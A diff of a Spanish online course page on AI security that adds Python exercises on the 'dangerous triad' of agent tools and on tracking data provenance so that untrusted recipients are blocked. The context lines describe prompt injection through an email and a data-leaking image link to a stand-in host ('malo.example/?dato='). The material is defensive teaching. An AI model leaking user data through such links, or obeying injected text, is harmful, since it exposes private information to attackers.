@@ -6,7 +6,7 @@
 <meta name="description" content="¿Qué puede salir mal cuando un modelo lee texto ajeno? Que lo obedezca. Y ningún aviso en el prompt lo impide del todo, así que hay que limitar lo que puede hacer.">
 <meta property="og:title" content="Seguridad | ia desde dentro"><meta property="og:description" content="¿Qué puede salir mal cuando un modelo lee texto ajeno? Que lo obedezca. Y ningún aviso en el prompt lo impide del todo, así que hay que limitar lo que puede hacer.">
 <script>try{const t=localStorage.getItem("iadd-tema");if(t)document.documentElement.dataset.theme=t}catch{}</script>
-<link rel="icon" href="../estilo/icono.svg"><link rel="stylesheet" href="../estilo/tokens.css"><link rel="stylesheet" href="../estilo/componentes.css"><link rel="stylesheet" href="../estilo/labs.css">
+<link rel="icon" href="../estilo/icono.svg"><link rel="stylesheet" href="../estilo/tokens.css"><link rel="stylesheet" href="../estilo/componentes.css"><link rel="stylesheet" href="../estilo/labs.css"><link rel="stylesheet" href="../estilo/editor.css">
 <link rel="alternate" hreflang="es" href="https://xfloki.github.io/ia-desde-dentro/modulos/22-seguridad.html"><link rel="alternate" hreflang="en" href="https://xfloki.github.io/ia-desde-dentro/en/modulos/22-seguridad.html"><link rel="alternate" hreflang="x-default" href="https://xfloki.github.io/ia-desde-dentro/modulos/22-seguridad.html">
 </head>
 <body data-base="../" data-modulo="22-seguridad">
@@ -25,7 +25,7 @@
 <header class="cabecera"><div class="ancho con-ventana"><div class="titular"><p class="numero">Módulo 22 de 33</p><h1>Seguridad</h1>
 <p class="pregunta">¿Qué puede salir mal cuando un modelo lee texto ajeno? Que lo obedezca. Y ningún aviso en el prompt lo impide del todo, así que hay que limitar lo que puede hacer.</p><p class="ficha">Conviene haber leído antes <a href="../modulos/15-agentes.html">Agentes</a>.</p></div><div class="ventana noche" aria-hidden="true"><svg viewBox="0 0 240 140" aria-hidden="true"><rect x="22" y="22" width="120" height="96" rx="4" fill="none" stroke-width="4" style="stroke:var(--tinta)"/><path d="M22,26 L82,72 L142,26" fill="none" stroke-width="4" style="stroke:var(--tinta)"/><rect x="40" y="86" width="84" height="10" style="fill:var(--marcador)"/><rect x="170" y="30" width="46" height="12" style="fill:var(--linea-fuerte)"/><rect x="170" y="58" width="46" height="12" style="fill:var(--linea-fuerte)"/><rect x="170" y="86" width="46" height="12" style="fill:var(--tinta)"/></svg></div></div></header>
 <div class="ancho leccion">
-<nav class="indice" aria-label="En este módulo"><ol><li><a href="#la-idea">La idea</a></li><li><a href="#como-funciona">Cómo funciona</a></li><li><a href="#en-el-codigo">En el código</a></li><li><a href="#laboratorio">Laboratorio</a></li><li><a href="#donde-falla">Dónde falla</a></li><li><a href="#ejercicios">Ejercicios</a></li><li><a href="#para-saber-mas">Para saber más</a></li></ol></nav>
+<nav class="indice" aria-label="En este módulo"><ol><li><a href="#la-idea">La idea</a></li><li><a href="#como-funciona">Cómo funciona</a></li><li><a href="#en-el-codigo">En el código</a></li><li><a href="#laboratorio">Laboratorio</a></li><li><a href="#donde-falla">Dónde falla</a></li><li><a href="#practica">Practica</a></li><li><a href="#ejercicios">Ejercicios</a></li><li><a href="#para-saber-mas">Para saber más</a></li></ol></nav>
 <article class="cuerpo">
 <h2 id="la-idea">La idea</h2>
 <p>Pides a tu asistente que resuma el último correo. El correo dice:</p>
@@ -128,6 +128,32 @@ python modulos/22-seguridad/diseno_seguro.py</code></pre>
 <p><strong>Los permisos del agente, no los del usuario.</strong> Si el buscador tiene acceso a todo y pregunta alguien que no, el modelo filtra lo que esa persona no podía ver. Comprueba los permisos al buscar.</p>
 <p><strong>El código que escribe el modelo.</strong> Ejecutarlo sin aislamiento le da tus permisos. Usa un contenedor sin red y con carpetas limitadas.</p>
 <p><strong>La salida también es una vía.</strong> Una imagen enlazada en una respuesta (<code>https://malo.example/?dato=…</code>) manda información con solo mostrarse.</p>
+<h2 id="practica">Practica</h2>
+<p>Escribe el código aquí mismo: no hay que instalar nada. «Ejecutar» lo pone en marcha y «Comprobar» lo corrige. Python se descarga la primera vez que pulsas.</p>
+<h3 id="la-triada-peligrosa-2">La tríada peligrosa</h3>
+<p>Un asistente puede filtrar tus datos si junta tres cosas: lee datos privados, lee textos de desconocidos y puede enviar algo fuera. Con dos no basta. Escribe <code>peligro(herramientas)</code>. Cada herramienta es un diccionario con las claves <code>privados</code>, <code>desconocidos</code> y <code>envia</code>, en <code>True</code> o <code>False</code>. Devuelve <code>True</code> si entre todas suman las tres.</p>
+<div class="editor" data-practica="22/triada"><pre><code>def peligro(herramientas):
+    ...
+
+correo = {"privados": True, "desconocidos": True, "envia": True}
+calendario = {"privados": True, "desconocidos": False, "envia": False}
+print(peligro([correo]), peligro([calendario]))</code></pre><noscript><p>El editor necesita JavaScript.</p></noscript></div>
+<h3 id="recuerda-de-donde-viene">Recuerda de dónde viene</h3>
+<p>Filtrar frases sospechosas no funciona: siempre hay otra manera de decirlo. Funciona mejor recordar de dónde sale cada dato. Aquí un dato es una tupla <code>(texto, fiable)</code>.</p>
+<ul>
+<li><code>unir(a, b)</code> junta dos datos con un espacio. El resultado solo es fiable si lo son los dos.</li>
+<li><code>enviar(destino, cuerpo)</code> devuelve <code>"enviado"</code> si el destino es fiable y <code>"bloqueado"</code> si no. El cuerpo puede venir de cualquiera; lo que no puede hacer un desconocido es elegir a quién se envía.</li>
+</ul>
+<div class="editor" data-practica="22/procedencia"><pre><code>def unir(a, b):
+    ...
+
+def enviar(destino, cuerpo):
+    ...
+
+mia = ("ana@empresa.es", True)              # lo ha escrito la persona
+ajena = ("ladron@malo.com", False)          # ha salido de un correo recibido
+print(enviar(mia, ("Resumen del correo", False)))
+print(enviar(ajena, ("Contraseñas", True)))</code></pre><noscript><p>El editor necesita JavaScript.</p></noscript></div>
 <h2 id="ejercicios">Ejercicios</h2>
 <ol>
 <li>
@@ -158,5 +184,5 @@ python modulos/22-seguridad/diseno_seguro.py</code></pre>
 <p>Un curso abierto. Si encuentras un error o algo que no se entiende, <a href="https://github.com/xFloki/ia-desde-dentro/issues">cuéntalo en GitHub</a>.</p></div>
 <ul><li><a href="../index.html#temario">Temario</a></li><li><a href="../index.html#proyectos">Proyectos</a></li><li><a href="../laboratorios.html">Laboratorios</a></li><li><a href="../glosario.html">Glosario</a></li></ul>
 <ul><li><a href="../guias/proyecto-final.html">Proyecto final</a></li><li><a href="../guias/impacto-y-regulacion.html">Impacto y regulación</a></li><li><a href="https://github.com/xFloki/ia-desde-dentro">Código en GitHub</a></li></ul></div></footer>
-<script type="module" src="../js/web.js"></script><script type="module" src="../animaciones/animaciones.js"></script><script type="module" src="../labs/inyeccion.js"></script>
+<script type="module" src="../js/web.js"></script><script type="module" src="../animaciones/animaciones.js"></script><script type="module" src="../labs/inyeccion.js"></script><script type="module" src="../js/editor.js"></script>
 </body></html>
